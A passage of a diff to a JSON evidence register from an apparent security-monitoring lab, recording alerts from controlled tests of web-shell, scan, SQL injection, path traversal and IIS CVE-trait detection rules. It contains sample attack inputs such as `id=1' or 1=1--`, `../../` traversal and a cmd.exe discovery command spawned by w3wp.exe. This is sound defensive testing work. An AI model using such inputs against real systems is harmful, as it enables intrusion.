+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-09-service-installed-alert.png",
-     "width": 600,
-     "height": 1578
+     "width": 2400,
+     "height": 1911
     },
     {
      "label": "Source event",
      "file": "ev-09-service-installed-event.png",
-     "width": 2094,
-     "height": 200
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "A new service was registered (event 7045). It was disabled, its program does not exist, and it was removed again.",
@@ -14918,19 +15949,19 @@
    "id": "EV-10",
    "kind": "detection",
    "title": "Suspicious Scheduled Task Created",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-10-scheduled-task-alert.png",
-     "width": 600,
-     "height": 1959
+     "width": 2400,
+     "height": 2291
     },
     {
      "label": "Source event",
      "file": "ev-10-scheduled-task-event.png",
-     "width": 2094,
-     "height": 200
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "`schtasks.exe` created a task that would run a file from a folder every user can write to. Its start date was in 2099.",
@@ -14946,19 +15977,19 @@
    "id": "EV-11",
    "kind": "detection",
    "title": "Defender Exclusion Added",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-11-defender-exclusion-alert.png",
-     "width": 600,
-     "height": 1983
+     "width": 2400,
+     "height": 2315
     },
     {
      "label": "Source event",
      "file": "ev-11-defender-exclusion-event.png",
-     "width": 2094,
-     "height": 200
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "A command line that contains the Defender exclusion command. It stood behind `if ($false)`, so Defender was never changed.",
@@ -14974,19 +16005,19 @@
    "id": "EV-12",
    "kind": "detection",
    "title": "Linux SSH Authentication Failure",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-12-ssh-failed-login-alert.png",
-     "width": 600,
-     "height": 1516
+     "width": 2400,
+     "height": 1850
     },
     {
      "label": "Source event",
      "file": "ev-12-ssh-failed-login-event.png",
-     "width": 2094,
-     "height": 177
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "A login with an invented user name was refused by the Ubuntu endpoint. The pipeline also cut the words after \"password\" from the message.",
@@ -15002,19 +16033,19 @@
    "id": "EV-13",
    "kind": "detection",
    "title": "Multiple Destination Port Connections",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-13-port-connections-alert.png",
-     "width": 600,
-     "height": 1821
+     "width": 2400,
+     "height": 2154
     },
     {
      "label": "Source event",
      "file": "ev-13-port-connections-event.png",
-     "width": 2094,
-     "height": 594
+     "width": 2400,
+     "height": 1950
     }
    ],
    "text": "Windows 11 connected to twelve ports of the Ubuntu endpoint within a second. Sysmon recorded each connection.",
@@ -15030,19 +16061,19 @@
    "id": "EV-14",
    "kind": "detection",
    "title": "IDS Port Scan",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-14-ids-port-scan-alert.png",
-     "width": 600,
-     "height": 1688
+     "width": 2400,
+     "height": 2021
     },
     {
      "label": "Source event",
      "file": "ev-14-ids-port-scan-event.png",
-     "width": 2094,
-     "height": 171
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "Suricata recognised a slow scan of the Ubuntu endpoint from its packets, without any software on the target.",
@@ -15058,19 +16089,19 @@
    "id": "EV-15",
    "kind": "detection",
    "title": "IDS Connections to Many Ports",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-15-ids-many-ports-alert.png",
-     "width": 600,
-     "height": 1770
+     "width": 2400,
+     "height": 2105
     },
     {
      "label": "Source event",
      "file": "ev-15-ids-many-ports-event.png",
-     "width": 2094,
-     "height": 1404
+     "width": 2400,
+     "height": 3630
     }
    ],
    "text": "The same scan as connection records: 32 connections to 32 ports, one alert.",
@@ -15086,19 +16117,19 @@
    "id": "EV-16",
    "kind": "detection",
    "title": "SQL Injection Pattern in a Web Request",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-16-sql-injection-alert.png",
-     "width": 600,
-     "height": 1614
+     "width": 2400,
+     "height": 1949
     },
     {
      "label": "Source event",
      "file": "ev-16-sql-injection-event.png",
-     "width": 2094,
-     "height": 171
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "A request with a typical SQL injection text, found in the web server log.",
@@ -15114,19 +16145,19 @@
    "id": "EV-17",
    "kind": "detection",
    "title": "IDS Web Attack Pattern",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-17-ids-web-attack-alert.png",
-     "width": 600,
-     "height": 1734
+     "width": 2400,
+     "height": 2069
     },
     {
      "label": "Source event",
      "file": "ev-17-ids-web-attack-event.png",
-     "width": 2094,
-     "height": 148
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "Suricata found the Log4Shell text in the address of a web request.",
@@ -15142,19 +16173,19 @@
    "id": "EV-18",
    "kind": "detection",
    "title": "Web Server Process Started a Shell",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-18-web-server-shell-alert.png",
-     "width": 600,
-     "height": 1959
+     "width": 2400,
+     "height": 2291
     },
     {
      "label": "Source event",
      "file": "ev-18-web-server-shell-event.png",
-     "width": 2094,
-     "height": 171
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "The web server process `w3wp.exe` started `cmd.exe`. This is a strong sign of a web shell.",
@@ -15170,19 +16201,19 @@
    "id": "EV-19",
    "kind": "detection",
    "title": "Web Server Process Wrote a Script or Program",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-19-web-server-wrote-file-alert.png",
-     "width": 600,
-     "height": 2049
+     "width": 2400,
+     "height": 2381
     },
     {
      "label": "Source event",
      "file": "ev-19-web-server-wrote-file-event.png",
-     "width": 2094,
-     "height": 148
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "The web server process wrote an `.aspx` file into its own folder, as an attacker would to leave a web shell. The first live test failed here, because Sysmon did not record this folder; after the correction it passed.",
@@ -15198,19 +16229,19 @@
    "id": "EV-24",
    "kind": "detection",
    "title": "IDS Vulnerability Scanner Identified",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-24-nessus-scan-alert.png",
-     "width": 600,
-     "height": 1748
+     "width": 2400,
+     "height": 2081
     },
     {
      "label": "Source event",
      "file": "ev-24-nessus-scan-event.png",
-     "width": 2094,
-     "height": 189
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "A real Nessus scan of the domain controller, started by hand with safe checks and without credentials. The scanner named itself in its web requests to the remote management port.",
@@ -15226,19 +16257,19 @@
    "id": "EV-25",
    "kind": "detection",
    "title": "Multiple Destination Port Connections",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-25-windows-10-ports-alert.png",
-     "width": 600,
-     "height": 1821
+     "width": 2400,
+     "height": 2154
     },
     {
      "label": "Source event",
      "file": "ev-25-windows-10-ports-event.png",
-     "width": 2094,
-     "height": 594
+     "width": 2400,
+     "height": 1950
     }
    ],
    "text": "The same test as EV-13, on Windows 10. It connected to twelve ports of the Ubuntu endpoint within a second, and Sysmon recorded each connection.",
@@ -15254,19 +16285,19 @@
    "id": "EV-27",
    "kind": "detection",
    "title": "Linux Systemd Service Created or Changed",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-27-systemd-service-alert.png",
-     "width": 600,
-     "height": 1810
+     "width": 2400,
+     "height": 2144
     },
     {
      "label": "Source event",
      "file": "ev-27-systemd-service-event.png",
-     "width": 2094,
-     "height": 177
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "A test service was created in the systemd folder of the Ubuntu endpoint, changed with a drop-in file, started once and removed. This is the alert for the new service file; the drop-in file raised a second one.",
@@ -15282,19 +16313,19 @@
    "id": "EV-28",
    "kind": "detection",
    "title": "IDS Unlisted Machine Contacts a Management Port",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-28-unlisted-machine-alert.png",
-     "width": 600,
-     "height": 1684
+     "width": 2400,
+     "height": 2019
     },
     {
      "label": "Source event",
      "file": "ev-28-unlisted-machine-event.png",
-     "width": 2094,
-     "height": 206
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "Kali, a machine that the lab does not know, reached port 22 of the Ubuntu endpoint at the start of its scan.",
@@ -15310,19 +16341,19 @@
    "id": "EV-29",
    "kind": "detection",
    "title": "IDS Authorised Scan Recorded",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-29-authorised-scan-alert.png",
-     "width": 600,
-     "height": 1684
+     "width": 2400,
+     "height": 2019
     },
     {
      "label": "Source event",
      "file": "ev-29-authorised-scan-event.png",
-     "width": 2094,
-     "height": 246
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "Kali scanned the Ubuntu endpoint again, this time as an authorised scanner. Both signature events carry the mark `authorised-scanner`, so only this low-severity record was raised and the four scan rules stayed silent.",
@@ -15333,33 +16364,660 @@
    "scenario": "S12",
    "alertRef": "0bdd6928ca17",
    "alertId": "A-290"
+  },
+  {
+   "id": "EV-32",
+   "kind": "detection",
+   "title": "ASP.NET Compile Followed by Unusual Child Process",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-32-compile-then-shell-alert.png",
+     "width": 2400,
+     "height": 1892
+    },
+    {
+     "label": "Source event",
+     "file": "ev-32-compile-then-shell-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "The web server process `w3wp.exe` started the Visual Basic compiler, and 25 seconds later `cmd.exe`. The order of the two is what the rule looks for.",
+   "limit": "The test page was compiled by its first visit. No vulnerability was used, and the command is fixed and harmless.",
+   "validation": "Alert traced to test S09",
+   "ruleId": "iis_compile_then_child",
+   "runId": "t20261224-082358",
+   "scenario": "S09",
+   "alertRef": "c2c0e3ba8a5b",
+   "alertId": "A-159"
+  },
+  {
+   "id": "EV-33",
+   "kind": "detection",
+   "title": "IIS Cookieless Path With Traversal (CVE-2026-105519 Traits)",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-33-cookieless-traversal-alert.png",
+     "width": 2400,
+     "height": 2144
+    },
+    {
+     "label": "Source event",
+     "file": "ev-33-cookieless-traversal-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "The network IDS recorded a request for `WebResource.axd` with the extra path part `(X(...))`, a trait described for CVE-2026-105519.",
+   "limit": "The rule finds the form of the request. No exploit was sent, and the server answered 404.",
+   "validation": "Alert traced to test S10",
+   "ruleId": "iis_cookieless_traversal",
+   "runId": "t20261224-082358",
+   "scenario": "S10",
+   "alertRef": "0f5f4ddbd1ab",
+   "alertId": "A-149"
+  },
+  {
+   "id": "EV-34",
+   "kind": "detection",
+   "title": "IIS Short File Name Probe Then Partial Content (CVE-2026-145705 Traits)",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-34-short-name-probe-alert.png",
+     "width": 2400,
+     "height": 1829
+    },
+    {
+     "label": "Source event",
+     "file": "ev-34-short-name-probe-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "A request for the short file name `DETECT~1.TXT` was answered with 404, and a request for a part of `sample.txt` with 206. The rule needs both from the same source.",
+   "limit": "Both answers are normal server behaviour. The alert shows the traits of CVE-2026-145705, not an attack with it.",
+   "validation": "Alert traced to test S10",
+   "ruleId": "iis_short_name_then_partial",
+   "runId": "t20261224-082358",
+   "scenario": "S10",
+   "alertRef": "adf0fc314822",
+   "alertId": "A-150"
+  },
+  {
+   "id": "EV-35",
+   "kind": "detection",
+   "title": "ASP.NET Runtime Compiled VB.NET Code",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-35-vb-compilation-alert.png",
+     "width": 2400,
+     "height": 2315
+    },
+    {
+     "label": "Source event",
+     "file": "ev-35-vb-compilation-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "The web server process started the compiler `vbc.exe`. This also happens in normal operation, so the severity is low.",
+   "limit": "A web page in Visual Basic causes this alert the first time it is opened. Alone it proves nothing.",
+   "validation": "Alert traced to test S09",
+   "ruleId": "iis_vb_compilation",
+   "runId": "t20261224-082358",
+   "scenario": "S09",
+   "alertRef": "c89801349209",
+   "alertId": "A-153"
+  },
+  {
+   "id": "EV-36",
+   "kind": "detection",
+   "title": "IIS Request With NemesIIS Traits (CVE-2026-142748)",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-36-nemesiis-request-alert.png",
+     "width": 2400,
+     "height": 1985
+    },
+    {
+     "label": "Source event",
+     "file": "ev-36-nemesiis-request-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "A request with `/.../.../` and `aspnet_webadmin` in its address, two traits described for CVE-2026-142748.",
+   "limit": "The rule finds the form of the request. No exploit was sent, and the server answered 404.",
+   "validation": "Alert traced to test S10",
+   "ruleId": "nemesiis_request",
+   "runId": "t20261224-082358",
+   "scenario": "S10",
+   "alertRef": "fb43af587f72",
+   "alertId": "A-158"
+  },
+  {
+   "id": "EV-37",
+   "kind": "detection",
+   "title": "SMB Connections to Several Hosts",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-37-smb-many-targets-alert.png",
+     "width": 2400,
+     "height": 2118
+    },
+    {
+     "label": "Source event",
+     "file": "ev-37-smb-many-targets-event.png",
+     "width": 2400,
+     "height": 1140
+    }
+   ],
+   "text": "Windows 11 opened port 445 on three other machines within 9 milliseconds. Sysmon recorded each connection.",
+   "limit": "Three connections are the minimum of the rule. Only connections were opened, no logon and no file access.",
+   "validation": "Alert traced to test S06",
+   "ruleId": "smb_many_targets",
+   "runId": "c20261224-054432",
+   "scenario": "S06",
+   "alertRef": "b1ae0d3bee4c",
+   "alertId": "A-122"
+  },
+  {
+   "id": "EV-38",
+   "kind": "detection",
+   "title": "Log4Shell-Style or OGNL Expression in a Web Request",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-38-expression-injection-alert.png",
+     "width": 2400,
+     "height": 1949
+    },
+    {
+     "label": "Source event",
+     "file": "ev-38-expression-injection-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "A Log4Shell text in the query of a web request, found in the web server log. The network IDS saw the same kind of request in EV-17.",
+   "limit": "The address in the text ends in `.invalid` and cannot exist. The test page does not use Log4j.",
+   "validation": "Alert traced to test S10",
+   "ruleId": "web_expression_injection",
+   "runId": "t20261224-082358",
+   "scenario": "S10",
+   "alertRef": "f2e212dbb288",
+   "alertId": "A-140"
+  },
+  {
+   "id": "EV-39",
+   "kind": "detection",
+   "title": "Path Traversal in a Web Request",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-39-path-traversal-alert.png",
+     "width": 2400,
+     "height": 1949
+    },
+    {
+     "label": "Source event",
+     "file": "ev-39-path-traversal-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "A web request asked for `../../detection-test.txt`, a path outside the web folder.",
+   "limit": "The test page ignores the value. The answer 200 is the normal page, not the file.",
+   "validation": "Alert traced to test S10",
+   "ruleId": "web_path_traversal",
+   "runId": "t20261224-082358",
+   "scenario": "S10",
+   "alertRef": "23ef2e1d5e5f",
+   "alertId": "A-141"
+  },
+  {
+   "id": "EV-40",
+   "kind": "detection",
+   "title": "Web Server Scan With Many Failed Requests",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-40-web-reconnaissance-alert.png",
+     "width": 2400,
+     "height": 2105
+    },
+    {
+     "label": "Source event",
+     "file": "ev-40-web-reconnaissance-event.png",
+     "width": 2400,
+     "height": 3630
+    }
+   ],
+   "text": "29 requests for pages that do not exist, all in the same second. The rule needs at least 20 failed requests for 10 different addresses.",
+   "limit": "A slow scan stays below the limit. A broken web application can also cause many errors.",
+   "validation": "Alert traced to test S10",
+   "ruleId": "web_reconnaissance",
+   "runId": "t20261224-082358",
+   "scenario": "S10",
+   "alertRef": "d79754567624",
+   "alertId": "A-148"
+  },
+  {
+   "id": "EV-41",
+   "kind": "detection",
+   "title": "Script File Created in a Web Folder",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-41-script-created-alert.png",
+     "width": 2400,
+     "height": 2274
+    },
+    {
+     "label": "Source event",
+     "file": "ev-41-script-created-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "PowerShell wrote `default.aspx` into a web folder. A file placed from outside the web server is one way to leave a web shell.",
+   "limit": "Only Windows 11 records its web folder. The file here was the harmless page of the test itself.",
+   "validation": "Alert traced to test S09",
+   "ruleId": "web_script_created",
+   "runId": "t20261224-082358",
+   "scenario": "S09",
+   "alertRef": "a3ed04a1c54a",
+   "alertId": "A-145"
+  },
+  {
+   "id": "EV-42",
+   "kind": "detection",
+   "title": "System Discovery From a Web Server Shell",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-42-web-server-discovery-alert.png",
+     "width": 2400,
+     "height": 1844
+    },
+    {
+     "label": "Source event",
+     "file": "ev-42-web-server-discovery-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "The web server process started `cmd.exe`, and this shell started `whoami.exe` 42 milliseconds later. This continues the process tree of EV-18.",
+   "limit": "The rule joins the shell and the command. The command is fixed and harmless.",
+   "validation": "Alert traced to test S09",
+   "ruleId": "web_server_discovery",
+   "runId": "t20261224-082358",
+   "scenario": "S09",
+   "alertRef": "cb36ea91ff72",
+   "alertId": "A-142"
+  },
+  {
+   "id": "EV-43",
+   "kind": "detection",
+   "title": "IDS Known Attack Signature",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-43-ids-attack-signature-alert.png",
+     "width": 2400,
+     "height": 2105
+    },
+    {
+     "label": "Source event",
+     "file": "ev-43-ids-attack-signature-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "A public Suricata signature recognised the start text of a Windows script tool in a message to the Ubuntu endpoint.",
+   "limit": "The message was one line of harmless text to the SSH port, which refused it. No attack took place and no command ran.",
+   "validation": "Alert traced to test S27",
+   "ruleId": "ids_attack_signature",
+   "runId": "t20261224-110946",
+   "scenario": "S27",
+   "alertRef": "8fa24fb2ee96",
+   "alertId": "A-160"
+  },
+  {
+   "id": "EV-44",
+   "kind": "detection",
+   "title": "IDS One Source Probes Several Hosts",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-44-ids-host-sweep-alert.png",
+     "width": 2400,
+     "height": 2081
+    },
+    {
+     "label": "Source event",
+     "file": "ev-44-ids-host-sweep-event.png",
+     "width": 2400,
+     "height": 1410
+    }
+   ],
+   "text": "One source reached four machines within three seconds. The picture shows the seven connection records of this test. The alert counted nine, because its time window also held one connection each from the next two tests. The last three records are closing packets, not new connections.",
+   "limit": "Normal administration that reaches four machines in a short time causes the same alert.",
+   "validation": "Alert traced to test S25",
+   "ruleId": "ids_host_sweep",
+   "runId": "t20261224-110946",
+   "scenario": "S25",
+   "alertRef": "7e81bbbe1f91",
+   "alertId": "A-168"
+  },
+  {
+   "id": "EV-45",
+   "kind": "detection",
+   "title": "IDS Many Different Attack Signatures",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-45-ids-many-signatures-alert.png",
+     "width": 2400,
+     "height": 2105
+    },
+    {
+     "label": "Source event",
+     "file": "ev-45-ids-many-signatures-event.png",
+     "width": 2400,
+     "height": 1320
+    }
+   ],
+   "text": "Six different public signatures matched within one connection to the Ubuntu endpoint. The rule needs five.",
+   "limit": "All six texts were in one harmless line, sent on purpose. Real activity would be spread over time.",
+   "validation": "Alert traced to test S27",
+   "ruleId": "ids_many_signatures",
+   "runId": "t20261224-110946",
+   "scenario": "S27",
+   "alertRef": "4f5b78939340",
+   "alertId": "A-167"
+  },
+  {
+   "id": "EV-46",
+   "kind": "detection",
+   "title": "IDS Service and Port Enumeration",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-46-ids-service-enumeration-alert.png",
+     "width": 2400,
+     "height": 2019
+    },
+    {
+     "label": "Source event",
+     "file": "ev-46-ids-service-enumeration-event.png",
+     "width": 2400,
+     "height": 1140
+    }
+   ],
+   "text": "The scan from Kali reached three database ports of the Ubuntu endpoint. Suricata has a public signature for each. It is the same scan as in EV-28.",
+   "limit": "The source is the alias of every unregistered machine. That it was Kali rests on the report of Kali itself (case).",
+   "validation": "Alert traced to test S11",
+   "ruleId": "ids_service_enumeration",
+   "runId": "t20261224-170056",
+   "scenario": "S11",
+   "alertRef": "1e757ed4da4c",
+   "alertId": "A-283"
+  },
+  {
+   "id": "EV-47",
+   "kind": "detection",
+   "title": "IDS SMB Service Probe",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Alert",
+     "file": "ev-47-ids-smb-probe-alert.png",
+     "width": 2400,
+     "height": 1983
+    },
+    {
+     "label": "Source event",
+     "file": "ev-47-ids-smb-probe-event.png",
+     "width": 2400,
+     "height": 930
+    }
+   ],
+   "text": "A machine offered only version 1 of the file sharing protocol SMB, as some scanners do.",
+   "limit": "Finds the greeting only. No exploit was sent, and nothing shows whether the target accepts version 1.",
+   "validation": "Alert traced to test S26",
+   "ruleId": "ids_smb_probe",
+   "runId": "t20261224-110946",
+   "scenario": "S26",
+   "alertRef": "3f771de5d60e",
+   "alertId": "A-166"
   }
  ],
- "withheld": [
+ "records": [
   {
-   "id": "EV-20",
-   "title": "Full-page originals of EV-04 to EV-19, EV-24, EV-25, EV-27, EV-28 and EV-29 (47 pictures; four alerts were captured twice, because the first window was too low, and one event table twice, because it also showed a connection of another test)",
-   "reason": "Show the Kibana frame, menus and search bars around the evidence. The public copies contain everything that matters"
+   "id": "AR-01",
+   "evidenceId": "EV-12",
+   "ruleId": "linux_ssh_auth_failure",
+   "alertId": "A-011",
+   "runId": "c20261224-054432",
+   "scenario": "S22",
+   "severity": "low",
+   "timestamp": "2026-12-24T05:48:51.059Z",
+   "eventTime": "2026-12-24T05:45:18.697Z",
+   "trigger": "The rule matches every authentication message of `sshd-session` that reports a failed password. One refused password is enough, so the severity is low.",
+   "fields": {
+    "event.dataset": "system.auth",
+    "event.category": "authentication",
+    "event.action": "ssh_login",
+    "event.outcome": "failure",
+    "host.name": "ENDPOINT-03",
+    "user.name": "LAB-TEST-USER-09",
+    "source.ip": "192.0.2.10",
+    "process.name": "sshd-session",
+    "system.auth.ssh.method": "password",
+    "agent.id": "[REDACTED — AGENT IDENTIFIER]",
+    "host.id": "[REDACTED — DEVICE IDENTIFIER]",
+    "host.mac": "[REDACTED — INFRASTRUCTURE IDENTIFIER]"
+   },
+   "shown": 9,
+   "original": 153
   },
   {
-   "id": "EV-21",
-   "title": "Complete campaign reports with raw alert documents",
-   "reason": "Contain agent IDs, machine GUIDs and full event documents. Public summaries are linked above"
+   "id": "AR-02",
+   "evidenceId": "EV-06",
+   "ruleId": "windows_failed_logon_threshold",
+   "alertId": "A-137",
+   "runId": "c20261224-054432",
+   "scenario": "S02",
+   "severity": "medium",
+   "timestamp": "2026-12-24T08:09:07.632Z",
+   "eventTime": "2026-12-24T08:06:27.666Z",
+   "trigger": "The rule counts failed logons for each `source.ip`. Six came from one address within its time window; five are needed.",
+   "fields": {
+    "source.ip": "192.0.2.12",
+    "kibana.alert.threshold_result.count": 6,
+    "kibana.alert.threshold_result.from": "2026-12-24T08:06:27.666Z"
+   },
+   "shown": 3,
+   "original": 106
   },
   {
-   "id": "EV-22",
-   "title": "Earlier dashboard pictures from campaigns",
-   "reason": "Replaced by EV-03, which shows the same dashboard with the final data"
+   "id": "AR-03",
+   "evidenceId": "EV-08",
+   "ruleId": "windows_privileged_group_change",
+   "alertId": "A-120",
+   "runId": "c20261224-054432",
+   "scenario": "S03",
+   "severity": "high",
+   "timestamp": "2026-12-24T08:08:46.572Z",
+   "eventTime": "2026-12-24T08:06:08.768Z",
+   "trigger": "Windows event 4728: the account in `user.target.name` was added to the group in `group.name`. The rule matches each new member of a security group, except in the default group of all domain users.",
+   "fields": {
+    "event.dataset": "system.security",
+    "event.code": "4728",
+    "event.action": "added-member-to-group",
+    "event.outcome": "success",
+    "host.name": "AD-SERVER-01",
+    "user.name": "AD-SERVER-01$",
+    "user.target.name": "LAB-TEST-USER-09",
+    "group.name": "LAB-TEST-USER-09-grp",
+    "agent.id": "[REDACTED — AGENT IDENTIFIER]",
+    "host.id": "[REDACTED — DEVICE IDENTIFIER]",
+    "host.mac": "[REDACTED — INFRASTRUCTURE IDENTIFIER]"
+   },
+   "shown": 8,
+   "original": 182
   },
   {
-   "id": "EV-23",
-   "title": "Alert register of 21 December 2026 (five Windows alerts)",
-   "reason": "The five rules are shown with their current versions in EV-04, EV-05, EV-07, EV-08 and EV-09"
+   "id": "AR-04",
+   "evidenceId": "EV-16",
+   "ruleId": "web_sql_injection",
+   "alertId": "A-143",
+   "runId": "t20261224-082358",
+   "scenario": "S10",
+   "severity": "medium",
+   "timestamp": "2026-12-24T08:28:37.686Z",
+   "eventTime": "2026-12-24T08:26:48.000Z",
+   "trigger": "The rule searches `url.query` for typical SQL injection text. Here it found `' or 1=1--`.",
+   "fields": {
+    "event.dataset": "iis.access",
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.12",
+    "destination.port": 80,
+    "http.request.method": "GET",
+    "http.response.status_code": 200,
+    "url.path": "/default.aspx",
+    "url.query": "id=1' or 1=1--",
+    "user_agent.original": "detection-test/1.0",
+    "agent.id": "[REDACTED — AGENT IDENTIFIER]",
+    "host.id": "[REDACTED — DEVICE IDENTIFIER]",
+    "host.mac": "[REDACTED — INFRASTRUCTURE IDENTIFIER]"
+   },
+   "shown": 10,
+   "original": 170
   },
   {
-   "id": "EV-26",
-   "title": "Results of the Nessus scan of test S23: summary and 32 findings as CSV, HTML and JSON. Generated by VANTAGE from read-only answers of the Nessus API, not an original Nessus export",
-   "reason": "Contain real lab addresses, machine names and details of the domain controller. The result in short is in the investigation"
+   "id": "AR-05",
+   "evidenceId": "EV-18",
+   "ruleId": "web_server_spawns_shell",
+   "alertId": "A-147",
+   "runId": "t20261224-082358",
+   "scenario": "S09",
+   "severity": "high",
+   "timestamp": "2026-12-24T08:28:46.709Z",
+   "eventTime": "2026-12-24T08:26:48.520Z",
+   "trigger": "The rule matches a shell whose parent is a web server process: `process.parent.name` is `w3wp.exe` and `process.name` is `cmd.exe`.",
+   "fields": {
+    "event.dataset": "windows.sysmon_operational",
+    "event.code": "1",
+    "event.action": "Process creation",
+    "host.name": "ENDPOINT-02",
+    "user.name": "detection-test",
+    "process.parent.name": "w3wp.exe",
+    "process.name": "cmd.exe",
+    "process.command_line": "\"cmd.exe\" /c echo detection-test & whoami & hostname",
+    "winlog.event_data.IntegrityLevel": "High",
+    "agent.id": "[REDACTED — AGENT IDENTIFIER]",
+    "host.id": "[REDACTED — DEVICE IDENTIFIER]",
+    "host.mac": "[REDACTED — INFRASTRUCTURE IDENTIFIER]"
+   },
+   "shown": 9,
+   "original": 205
+  },
+  {
+   "id": "AR-06",
+   "evidenceId": "EV-42",
+   "ruleId": "web_server_discovery",
+   "alertId": "A-142",
+   "runId": "t20261224-082358",
+   "scenario": "S09",
+   "severity": "high",
+   "timestamp": "2026-12-24T08:28:37.682Z",
+   "eventTime": "2026-12-24T08:26:48.520Z",
+   "trigger": "The rule needs two events in order within one minute: a web server process starts a shell, and that shell starts a discovery command, here `whoami`. The document keeps only the values that both events share, so it names no single process.",
+   "fields": {
+    "event.dataset": "windows.sysmon_operational",
+    "event.code": "1",
+    "event.action": "Process creation",
+    "host.name": "ENDPOINT-02",
+    "user.name": "detection-test",
+    "process.args": "whoami",
+    "agent.id": "[REDACTED — AGENT IDENTIFIER]",
+    "host.id": "[REDACTED — DEVICE IDENTIFIER]",
+    "host.mac": "[REDACTED — INFRASTRUCTURE IDENTIFIER]"
+   },
+   "shown": 6,
+   "original": 187
+  },
+  {
+   "id": "AR-07",
+   "evidenceId": "EV-19",
+   "ruleId": "web_server_writes_code",
+   "alertId": "A-144",
+   "runId": "t20261224-082358",
+   "scenario": "S09",
+   "severity": "high",
+   "timestamp": "2026-12-24T08:28:43.643Z",
+   "eventTime": "2026-12-24T08:26:48.640Z",
+   "trigger": "The rule matches a script or program file written by a web server process: `process.name` is `w3wp.exe` and `file.extension` is `aspx`.",
+   "fields": {
+    "event.dataset": "windows.sysmon_operational",
+    "event.code": "11",
+    "event.action": "FileCreate",
+    "host.name": "ENDPOINT-02",
+    "user.name": "detection-test",
+    "process.name": "w3wp.exe",
+    "file.path": "C:\\inetpub\\detection-test\\uploads\\detection-test-upload.aspx",
+    "file.extension": "aspx",
+    "agent.id": "[REDACTED — AGENT IDENTIFIER]",
+    "host.id": "[REDACTED — DEVICE IDENTIFIER]",
+    "host.mac": "[REDACTED — INFRASTRUCTURE IDENTIFIER]"
+   },
+   "shown": 8,
+   "original": 184
+  },
+  {
+   "id": "AR-08",
+   "evidenceId": "EV-17",
+   "ruleId": "ids_web_attack",
